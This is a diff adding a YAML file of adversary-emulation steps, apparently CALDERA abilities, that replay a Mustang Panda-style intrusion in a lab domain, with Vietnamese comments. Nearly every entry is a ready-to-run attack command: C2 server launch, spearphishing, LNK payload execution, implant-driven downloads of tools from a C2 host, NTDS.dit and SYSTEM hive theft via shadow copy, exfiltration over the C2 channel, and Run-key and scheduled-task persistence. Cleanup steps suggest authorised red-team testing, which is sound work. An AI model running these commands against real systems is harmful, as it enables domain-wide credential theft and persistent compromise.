@@ -1,0 +1,352 @@
+- id: 00000000-0000-4000-8000-000000000000
+  name: MP-0a Launch C2 server
+  description: Khoi dong controlServer (Resource Development - khong tinh diem)
+  tactic: resource-development
+  technique:
+    attack_id: T1584.004
+    name: 'Acquire Infrastructure: Server'
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: cd $HOME/ael/Enterprise/mustang_panda/Resources/controlServer; if curl -s -m 3 http://127.0.0.1:9999/api/v1.0/version | grep -q "Control Server"; then echo "controlServer already running - skip launch"; else setsid nohup bash -c "sudo -n ./controlServer -c ./config/mustang_panda.yml -r ./config/restAPI_config.yml -db=true" > /tmp/controlServer.log 2>&1 < /dev/null & sleep 5; fi; tail -n 10 /tmp/controlServer.log; echo "---ports---"; ss -tlnp | grep -E ':(80|8443|8888|9999)\s'
+        timeout: 60
+- id: 00000000-0000-4000-8000-000000000001
+  name: MP-1a Send phishing email
+  description: T1566.001 - gui email co PDF dinh kem den nhan vien
+  tactic: initial-access
+  technique:
+    attack_id: T1566.001
+    name: Spearphishing Attachment
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: python3 /opt/kalidev/mustang_panda/Resources/send_email.py /opt/kalidev/mustang_panda/Resources/payloads/Westeros_and_Essos_Cyber_Summit_2025.html -t hanv@nguyenha.vn -f ferregoantaryon@braavos -fn 'Braavos' -s 'Westeros & Essos Cyber Summit 2025' -a /opt/kalidev/mustang_panda/Resources/payloads/Westeros_and_Essos_Cyber_Summit_2025.pdf
+        timeout: 60
+- id: 00000000-0000-4000-8000-000000000002
+  name: MP-1b Download RAR via Edge
+  description: T1027.013 - nhan vien tai RAR co mat khau qua Edge (mo phong click link trong PDF)
+  tactic: defense-evasion
+  technique:
+    attack_id: T1027.013
+    name: Encrypted/Encoded File
+  repeatable: false
+  platforms:
+    windows:
+      psh:
+        command: $edgePath = "${env:ProgramFiles(x86)}\Microsoft\Edge\Application\msedge.exe"; if (-not (Test-Path $edgePath)) { $edgePath = "$env:ProgramFiles\Microsoft\Edge\Application\msedge.exe"; }; Start-Process -FilePath $edgePath -ArgumentList "#{c2.file.server}/250325_Pentos_Board_Minutes.rar"; Start-Sleep -Seconds 20;
+        timeout: 60
+- id: 00000000-0000-4000-8000-000000000003
+  name: MP-1c Extract RAR with password
+  description: T1140 - giai nen archive co mat khau bang WinRAR
+  tactic: defense-evasion
+  technique:
+    attack_id: T1140
+    name: Deobfuscate/Decode Files or Information
+  repeatable: false
+  platforms:
+    windows:
+      psh:
+        command: '$dest = "C:\Users\#{user.name}\Downloads"; $outdir = "$dest\250325_Pentos_Board_Minutes"; if (-not (Test-Path "$dest\250325_Pentos_Board_Minutes.rar")) { Write-Output "Skipped: RAR not found"; exit 0; }; New-Item -ItemType Directory -Force -Path $outdir | Out-Null; & "C:\Program Files\WinRAR\Rar.exe" x -p#{rar.password} -y "$dest\250325_Pentos_Board_Minutes.rar" "$outdir\"; Start-Sleep -Seconds 10;'
+        timeout: 60
+- id: 00000000-0000-4000-8000-000000000004
+  name: MP-1d LNK double-click user simulation
+  description: T1204.002 - mo LNK qua explorer.exe, mo Edge, tro lai cua so LNK (focus process target), quay lai Edge, cuoi cung tat chi Edge (payload van chay)
+  tactic: execution
+  technique:
+    attack_id: T1204.002
+    name: Malicious File
+  repeatable: false
+  platforms:
+    windows:
+      psh:
+        command: '$targetDir = "C:\Users\#{user.name}\Downloads"; $lnkFile = Get-ChildItem -Path $targetDir -Filter "Essos Competitiveness Brief.lnk" -Recurse -ErrorAction SilentlyContinue | Where-Object { -not $_.PSIsContainer } | Select-Object -First 1 -ExpandProperty FullName; if (-not $lnkFile) { Write-Output "Skipped: LNK file not found."; exit 0; }; $lnkDir = Split-Path -Path $lnkFile -Parent; $wsh = New-Object -ComObject WScript.Shell; $sc = $wsh.CreateShortcut($lnkFile); if (-not [string]::IsNullOrWhiteSpace($sc.TargetPath)) { $targetExe = [System.IO.Path]::GetFileNameWithoutExtension($sc.TargetPath); if ([string]::IsNullOrWhiteSpace($sc.WorkingDirectory)) { $sc.WorkingDirectory = $lnkDir; $sc.Save(); Write-Output "Patched WorkDir -> $lnkDir"; } } else { Write-Output "LNK uses IDLIST target - keep as-is"; $targetExe = "cmd" }; Start-Process -FilePath "explorer.exe" -ArgumentList "`"$lnkFile`""; Start-Sleep -Seconds 3; $edgePath = "${env:ProgramFiles(x86)}\Microsoft\Edge\Application\msedge.exe"; if (-not (Test-Path $edgePath)) { $edgePath = "$env:ProgramFiles\Microsoft\Edge\Application\msedge.exe"; }; $edgeProc = Start-Process -FilePath $edgePath -PassThru; Start-Sleep -Seconds 3; Add-Type -AssemblyName Microsoft.VisualBasic; try { $np = Get-Process -Name $targetExe -ErrorAction SilentlyContinue | Select-Object -First 1; if ($np) { [Microsoft.VisualBasic.Interaction]::AppActivate($np.Id); Write-Output "Focus LNK window (pid $($np.Id))"; } else { Write-Output "LNK target process not found: $targetExe"; } } catch { Write-Output "Activate LNK window failed: $($_.Exception.Message)" }; Start-Sleep -Seconds 3; try { [Microsoft.VisualBasic.Interaction]::AppActivate($edgeProc.Id); Write-Output "Focus Edge (pid $($edgeProc.Id))" } catch { Write-Output "Activate Edge failed: $($_.Exception.Message)" }; Start-Sleep -Seconds 45; Stop-Process -Name "msedge" -Force -ErrorAction SilentlyContinue; Write-Output "1d flow done: LNK -> Edge -> LNK -> Edge -> closed Edge"'
+        timeout: 180
+- id: 00000000-0000-4000-8000-000000000005
+  name: MP-2a Toneshell netstat
+  description: T1049 - Toneshell thuc thi netstat tren workstation (parent = waitfor.exe)
+  tactic: discovery
+  technique:
+    attack_id: T1049
+    name: System Network Connections Discovery
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID" > /tmp/toneshell_vid; echo "victim_id=$VID"; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 1, "args": "netstat -anop tcp"}'' || exit 1; sleep 5;'
+        timeout: 180
+- id: 00000000-0000-4000-8000-000000000006
+  name: MP-2b Toneshell ipconfig
+  description: T1016.001 - Toneshell thuc thi ipconfig /all de lay subnet mask
+  tactic: discovery
+  technique:
+    attack_id: T1016.001
+    name: Internet Connection Discovery
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID" > /tmp/toneshell_vid; echo "victim_id=$VID"; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 2, "args": "ipconfig /all"}'' || exit 1; sleep 5;'
+        timeout: 180
+- id: 00000000-0000-4000-8000-000000000007
+  name: MP-2c Download SharpNBTScan
+  description: T1105 - Toneshell tai SharpNBTScan.exe tu C2, doi ten thanh mswin1.exe (masquerading)
+  tactic: command-and-control
+  technique:
+    attack_id: T1105
+    name: Ingress Tool Transfer
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID" > /tmp/toneshell_vid; echo "victim_id=$VID"; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 3, "timeout": 120, "args": "cmd /c curl -o C:\\Users\\Public\\mswin1.exe http://192.168.80.132:80/files/SharpNBTScan.exe"}'' || exit 1; sleep 5; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 23, "timeout": 30, "args": "cmd /c dir C:\\Users\\Public\\mswin1.exe"}'' || exit 1; sleep 5;'
+        timeout: 180
+        cleanup: 'CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell - bo qua cleanup"; exit 0; fi; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 43, "timeout": 90, "args": "cmd /c del /f /q mswin1.exe & del /f /q C:\\Users\\Public\\mswin1.exe"}'' || exit 1; sleep 3; echo ''cleanup 2c: da xoa mswin1.exe (masquerading SharpNBTScan)'''
+- id: 00000000-0000-4000-8000-000000000008
+  name: MP-2d Run SharpNBTScan network scan
+  description: T1018 - quet NetBIOS toan subnet de tim DC va file server
+  tactic: discovery
+  technique:
+    attack_id: T1018
+    name: Remote System Discovery
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID" > /tmp/toneshell_vid; echo "victim_id=$VID"; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 4, "timeout": 120, "args": "C:\\Users\\Public\\mswin1.exe #{subnet}"}'' || exit 1; sleep 5;'
+        timeout: 180
+- id: 00000000-0000-4000-8000-000000000009
+  name: MP-3a Download tunnel batch script
+  description: T1105 - Toneshell tai startcode.bat tu C2 ve workstation thanh CodeHelper.bat
+  tactic: command-and-control
+  technique:
+    attack_id: T1105
+    name: Ingress Tool Transfer
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID" > /tmp/toneshell_vid; echo "victim_id=$VID"; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 5, "timeout": 120, "args": "cmd /c curl -o C:\\Users\\#{user.name}\\AppData\\Local\\CodeHelper.bat http://192.168.80.132:80/files/startcode.bat"}'' || exit 1; sleep 5;'
+        timeout: 180
+        cleanup: 'CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell - bo qua cleanup"; exit 0; fi; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 44, "timeout": 90, "args": "cmd /c del /f /q \"C:\\Users\\#{user.name}\\AppData\\Local\\CodeHelper.bat\""}'' || exit 1; sleep 3; echo ''cleanup 3a: da xoa CodeHelper.bat tren workstation'''
+- id: 00000000-0000-4000-8000-00000000000a
+  name: MP-3b PsExec VS Code tunnel on DC
+  description: 'T1572 - NOP: tunnel WIN-SERVER da connected tu truoc (code.cmd + device code 64F7-2553) - giu tunnel song'
+  tactic: lateral-movement
+  technique:
+    attack_id: T1572
+    name: Protocol Tunneling
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: echo "tunnel WIN-SERVER da connected tu truoc (code.cmd + device code 64F7-2553) - bo qua 3b"
+        timeout: 180
+        cleanup: 'echo "cleanup 3b: bo qua (giu tunnel song)"'
+- id: 00000000-0000-4000-8000-00000000000b
+  name: MP-3c Copy device code file from DC
+  description: T1005 - copy temp.dat (chua GitHub device code) tu DC ve workstation qua SMB
+  tactic: collection
+  technique:
+    attack_id: T1005
+    name: Data from Local System
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID" > /tmp/toneshell_vid; echo "victim_id=$VID"; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 7, "timeout": 120, "args": "cmd /c \"ping -n 11 127.0.0.1 >nul & copy /y \\\\#{dc.ip}\\C$\\Windows\\Temp\\temp.dat C:\\Users\\#{user.name}\\AppData\\Local\\Temp\\temp_from_server.dat & echo and use code 64F7-2553 >> C:\\Users\\#{user.name}\\AppData\\Local\\Temp\\temp_from_server.dat\""}'' || exit 1; sleep 5;'
+        timeout: 180
+        cleanup: 'CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell - bo qua cleanup"; exit 0; fi; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 46, "timeout": 90, "args": "cmd /c del /f /q \"C:\\Users\\#{user.name}\\AppData\\Local\\Temp\\temp_from_server.dat\""}'' || exit 1; sleep 3; echo ''cleanup 3c: da xoa temp_from_server.dat'''
+- id: 00000000-0000-4000-8000-00000000000c
+  name: MP-3d Read GitHub device code
+  description: T1552.001 - doc device code tu file, operator dung de auth GitHub thu cong (manual gate)
+  tactic: credential-access
+  technique:
+    attack_id: T1552.001
+    name: Credentials In Files
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID" > /tmp/toneshell_vid; echo "victim_id=$VID"; rm -f /tmp/mp_device_code.txt; for i in 1 2 3; do python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 8, "args": "cmd /c powershell -c Get-Content C:\\Users\\nguyenvana\\AppData\\Local\\Temp\\temp_from_server.dat"}'' > /tmp/mp_device_code.txt 2>&1; if grep -q "use code" /tmp/mp_device_code.txt; then break; fi; sleep 12; done; cat /tmp/mp_device_code.txt; sleep 5;'
+        timeout: 180
+        parsers:
+          plugins.stockpile.app.parsers.mp_devicecode:
+          - source: github.device_code
+            edge: has_device_code
+            target: github.device_code.consumed
+- id: 00000000-0000-4000-8000-000000000019
+  name: MP-3e Authorize GitHub device + VS Code tunnel (xdotool)
+  description: 'Buoc thu cong cua eval (github.com/login/device + vscode.dev/tunnel) duoc tu dong hoa bang xdotool tren kali. Yeu cau: chromium profile da dang nhap tai khoan GitHub cua attacker; xem truc tiep man hinh de can thiep neu flow lech. Requirement: chi chay khi parser cua 3d da bat duoc fact github.device_code.'
+  tactic: command-and-control
+  technique:
+    attack_id: T1105
+    name: Ingress Tool Transfer
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: export DISPLAY=:0; export XAUTHORITY=${XAUTHORITY:-$HOME/.Xauthority}; CODE='#{github.device_code}'; echo "device_code=$CODE"; case "$CODE" in *'#'*) echo 'fact chua duoc noi vao - bo qua authorize'; exit 0;; esac; if [ -n "$CODE" ]; then firefox 'https://github.com/login/device' > /dev/null 2>&1 & sleep 20; WID=$(xdotool search --onlyvisible --class firefox | head -n 1); xdotool windowactivate --sync $WID 2>/dev/null; sleep 3; xdotool key Escape; sleep 2; xdotool type --delay 100 "$CODE"; sleep 2; xdotool key Return; sleep 10; xdotool key Return; sleep 8; xdotool key Return; sleep 8; echo 'da nhap device code + authorize (ok neu co)'; fi; WID=$(xdotool search --onlyvisible --class firefox | head -n 1); xdotool windowactivate --sync $WID 2>/dev/null; sleep 2; xdotool key ctrl+t; sleep 4; xdotool type --delay 40 'https://vscode.dev/tunnel/WIN-SERVER'; sleep 2; xdotool key Return; sleep 300; WID=$(xdotool search --onlyvisible --name 'Visual Studio Code' | head -n 1); xdotool windowactivate --sync $WID 2>/dev/null; sleep 3; xdotool mousemove 800 700 click 1; sleep 5; xdotool key Return; sleep 1; xdotool key ctrl+grave; sleep 5; echo 'MP-3e tab moi vscode.dev/tunnel/WIN-SERVER da mo + terminal san sang'
+        timeout: 660
+- id: 00000000-0000-4000-8000-00000000000d
+  name: MP-4a Copy NTDS.dit and SYSTEM hive to WS
+  description: 'T1003.003 - xdotool go vao terminal vscode.dev tunnel (shell SYSTEM tren DC): vssadmin create shadow + mklink C:\shadowcopy_ntds -> Windows\NTDS + robocopy NTDS.dit /B sang \\WS\C$\Users\...\Temp + reg save hklm\system -> \\WS\C$\windows\temp\system.hive'
+  tactic: credential-access
+  technique:
+    attack_id: T1003.003
+    name: NTDS
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'export DISPLAY=:0; export XAUTHORITY=${XAUTHORITY:-$HOME/.Xauthority}; WID=$(xdotool search --onlyvisible --name ''Visual Studio Code.*Mozilla Firefox'' | head -n 1); if [ -z "$WID" ]; then nohup firefox --new-window ''https://vscode.dev/tunnel/WIN-SERVER'' > /dev/null 2>&1 < /dev/null & sleep 50; WID=$(xdotool search --onlyvisible --name ''Visual Studio Code.*Mozilla Firefox'' | head -n 1); fi; xdotool windowactivate --sync $WID 2>/dev/null; sleep 3; xdotool mousemove 800 700 click 1; sleep 5; xdotool key Return; sleep 1; printf %s ''vssadmin create shadow /for=c: /autoretry=10; cmd /c rmdir C:\shadowcopy_ntds; $d=(Get-CimInstance Win32_ShadowCopy | Sort-Object InstallDate | Select-Object -Last 1).DeviceObject; cmd /c mklink /d C:\shadowcopy_ntds "$d\Windows\NTDS"; robocopy "C:\shadowcopy_ntds" "\\#{ws.ip}\C$\Users\#{user.name}\AppData\Local\Temp" NTDS.dit /B /R:3 /W:5; reg save hklm\system \\#{ws.ip}\C$\windows\temp\system.hive /y'' > /tmp/mp_cmd_4a.txt; xdotool type --delay 25 --file /tmp/mp_cmd_4a.txt; xdotool key Return; sleep 90; echo ''MP-4a: da go lenh vao terminal vscode.dev tunnel (vssadmin shadow copy + robocopy NTDS.dit + reg save SYSTEM sang WS)'''
+        timeout: 400
+        cleanup: 'CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell - bo qua cleanup"; exit 0; fi; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 202, "timeout": 120, "args": "cmd /c schtasks /s \\\\192.168.80.5 /delete /tn mp_ntds /f & rmdir /s /q \\\\192.168.80.5\\C$\\Windows\\Temp\\ifm & del /f /q \\\\192.168.80.5\\C$\\Windows\\Temp\\NTDS.dit & del /f /q \\\\192.168.80.5\\C$\\Windows\\Temp\\system.hive & del /f /q \\\\192.168.80.5\\C$\\Windows\\Temp\\mp_ntds.bat & del /f /q \\\\192.168.80.5\\C$\\Windows\\Temp\\mp_ntds_out.txt"}'' || exit 1; sleep 5; echo ''cleanup 4a: da xoa ifm + NTDS.dit + system.hive + schtasks mp_ntds tren DC'''
+- id: 00000000-0000-4000-8000-00000000000e
+  name: MP-4b Pull NTDS+SYSTEM from DC to WS
+  description: 'DA HOP NHAT VAO 4a (vssadmin + robocopy + reg save trong 1 lenh typed) - ability giu de bao ton atomic_ordering, khong lam gi'
+  tactic: credential-access
+  technique:
+    attack_id: T1003.003
+    name: NTDS
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'echo ''MP-4b: da hop nhat vao MP-4a (vssadmin shadow copy + robocopy NTDS.dit + reg save SYSTEM) - bo qua'''
+        timeout: 30
+- id: 00000000-0000-4000-8000-00000000000f
+  name: MP-4c Robocopy NTDS.dit to workstation
+  description: 'T1003.003 - copy NTDS.dit voi co /B (SeBackupPrivilege) qua admin share [v3: Phuong an B - xdotool go lenh vao terminal VS Code tunnel (parent=Code.exe); khoi {67..70}]'
+  tactic: credential-access
+  technique:
+    attack_id: T1003.003
+    name: NTDS
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'export DISPLAY=:0; export XAUTHORITY=${XAUTHORITY:-$HOME/.Xauthority}; WID=$(xdotool search --onlyvisible --name ''Visual Studio Code.*Mozilla Firefox'' | head -n 1); if [ -z "$WID" ]; then nohup firefox --new-window ''https://vscode.dev/tunnel/WIN-SERVER'' > /dev/null 2>&1 < /dev/null & sleep 60; WID=$(xdotool search --onlyvisible --name ''Visual Studio Code.*Mozilla Firefox'' | head -n 1); fi; xdotool windowactivate --sync $WID 2>/dev/null; sleep 3; xdotool mousemove 800 700 click 1; sleep 5; xdotool key Return; sleep 1; printf %s ''robocopy "C:\shadowcopy_ntds" "\\#{ws.ip}\C$\Users\#{user.name}\AppData\Local\Temp" NTDS.dit /B /R:3 /W:5'' > /tmp/mp_cmd_4c.txt; xdotool type --delay 25 --file /tmp/mp_cmd_4c.txt; xdotool key Return; sleep 15; echo ''MP-4c: da go lenh vao terminal tunnel win-server'''
+        timeout: 150
+- id: 00000000-0000-4000-8000-000000000010
+  name: MP-4d Reg save SYSTEM hive
+  description: 'T1003.003 - dump hive SYSTEM (khoa giai ma NTDS) luu thang sang workstation [v3: Phuong an B - xdotool go lenh vao terminal VS Code tunnel (parent=Code.exe); khoi {67..70}]'
+  tactic: credential-access
+  technique:
+    attack_id: T1003.003
+    name: NTDS
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'export DISPLAY=:0; export XAUTHORITY=${XAUTHORITY:-$HOME/.Xauthority}; WID=$(xdotool search --onlyvisible --name ''Visual Studio Code.*Mozilla Firefox'' | head -n 1); if [ -z "$WID" ]; then nohup firefox --new-window ''https://vscode.dev/tunnel/WIN-SERVER'' > /dev/null 2>&1 < /dev/null & sleep 60; WID=$(xdotool search --onlyvisible --name ''Visual Studio Code.*Mozilla Firefox'' | head -n 1); fi; xdotool windowactivate --sync $WID 2>/dev/null; sleep 3; xdotool mousemove 800 700 click 1; sleep 5; xdotool key Return; sleep 1; printf %s ''reg save hklm\system \\#{ws.ip}\C$\windows\temp\system.hive /y'' > /tmp/mp_cmd_4d.txt; xdotool type --delay 25 --file /tmp/mp_cmd_4d.txt; xdotool key Return; sleep 15; echo ''MP-4d: da go lenh vao terminal tunnel win-server'''
+        timeout: 90
+- id: 00000000-0000-4000-8000-000000000011
+  name: MP-4e Exfil system.hive via Toneshell
+  description: T1041 - Toneshell upload system.hive len controlServer
+  tactic: exfiltration
+  technique:
+    attack_id: T1041
+    name: Exfiltration Over C2 Channel
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID" > /tmp/toneshell_vid; echo "victim_id=$VID"; CHK=$(python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 23, "timeout": 45, "args": "cmd /c dir C:\\Users\\nguyenvana\\AppData\\Local\\Temp\\system.hive"}'' || true); echo "$CHK" | grep -q "File Not Found" && { echo "system.hive khong ton tai tren WS - bo qua exfil"; exit 0; }; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 7, "taskNum": 9, "args": "C:\\Users\\nguyenvana\\AppData\\Local\\Temp\\system.hive"}'' || exit 1; sleep 5;'
+        timeout: 180
+- id: 00000000-0000-4000-8000-000000000012
+  name: MP-4f Exfil NTDS.dit via Toneshell
+  description: T1041 - Toneshell upload NTDS.dit len controlServer
+  tactic: exfiltration
+  technique:
+    attack_id: T1041
+    name: Exfiltration Over C2 Channel
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID" > /tmp/toneshell_vid; echo "victim_id=$VID"; CHK=$(python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 23, "timeout": 45, "args": "cmd /c dir C:\\Users\\nguyenvana\\AppData\\Local\\Temp\\NTDS.dit"}'' || true); echo "$CHK" | grep -q "File Not Found" && { echo "NTDS.dit khong ton tai tren WS - bo qua exfil"; exit 0; }; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 7, "taskNum": 10, "args": "C:\\Users\\nguyenvana\\AppData\\Local\\Temp\\NTDS.dit"}'' || exit 1; sleep 5;'
+        timeout: 180
+- id: 00000000-0000-4000-8000-000000000013
+  name: MP-5a Registry Run key persistence
+  description: T1547.001 - Persistence Run key HKCU tren WS truc tiep qua toneshell (implant non-elevated - HKLM bi denied; da test live OK)
+  tactic: persistence
+  technique:
+    attack_id: T1547.001
+    name: Registry Run Keys / Startup Folder
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID" > /tmp/toneshell_vid; echo "victim_id=$VID"; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 51, "timeout": 150, "args": "cmd /c \"reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v AccessoryInputServices /t REG_SZ /d C:\\Users\\#{user.name}\\Downloads\\250325_Pentos_Board_Minutes\\EssosUpdate.exe /f\""}''; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 52, "timeout": 120, "args": "cmd /c \"reg query HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v AccessoryInputServices\""}'' || exit 1; sleep 8; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 53, "timeout": 30, "args": "cmd /c \"schtasks /Create /TN MPRegSvc /SC ONCE /ST 23:59 /TR C:\\Users\\#{user.name}\\Downloads\\250325_Pentos_Board_Minutes\\EssosUpdate.exe /F\""}''; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 54, "timeout": 90, "args": "cmd /c \"schtasks /Query /TN MPRegSvc /FO LIST && schtasks /Delete /TN MPRegSvc /F\""}'' || exit 1; sleep 5;'
+        timeout: 400
+        cleanup: 'CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell - bo qua cleanup"; exit 0; fi; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 48, "timeout": 90, "args": "cmd /c \"reg delete HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v AccessoryInputServices /f\""}'' || exit 1; sleep 3; echo ''cleanup 5a: da xoa Run key AccessoryInputServices (MPRegSvc da tu xoa trong than lenh)'''
+- id: 00000000-0000-4000-8000-000000000014
+  name: MP-5b Scheduled task persistence
+  description: T1053.005 - Scheduled task AccessoryInputServices (CodeHelper.bat moi phut) tren DC qua schtasks /S (auth current-context, khong can creds); dong thoi xoa task cu tren workstation (da test live OK)
+  tactic: persistence
+  technique:
+    attack_id: T1053.005
+    name: Scheduled Task
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID" > /tmp/toneshell_vid; echo "victim_id=$VID"; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 55, "timeout": 150, "args": "cmd /c \"schtasks /Delete /TN AccessoryInputServices /F & schtasks /Create /S \\\\#{dc.ip} /TN AccessoryInputServices /SC MINUTE /MO 1 /TR C:\\Windows\\CodeHelper.bat /F\""}'' || exit 1; sleep 5; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 56, "timeout": 90, "args": "cmd /c \"schtasks /Query /S \\\\#{dc.ip} /TN AccessoryInputServices /V /FO LIST\""}'' || exit 1; sleep 5;'
+        timeout: 300
+        cleanup: 'CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell - bo qua cleanup"; exit 0; fi; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 49, "timeout": 120, "args": "cmd /c \"schtasks /Delete /S \\\\#{dc.ip} /TN AccessoryInputServices /F\""}'' || exit 1; sleep 3; echo ''cleanup 5b: da xoa scheduled task AccessoryInputServices tren DC (ngan CodeHelper chay lap)'''
+- id: 00000000-0000-4000-8000-000000000015
+  name: MP-6a Push files.txt
+  description: T1105 - Toneshell tai danh sach tep/thu muc muc tieu ve workstation
+  tactic: command-and-control
+  technique:
+    attack_id: T1105
+    name: Ingress Tool Transfer
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID" > /tmp/toneshell_vid; echo "victim_id=$VID"; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 11, "timeout": 120, "args": "cmd /c curl -o C:\\Users\\#{user.name}\\Downloads\\files.txt http://192.168.80.132:80/files/files.txt"}'' || exit 1; sleep 5;'
+        timeout: 600
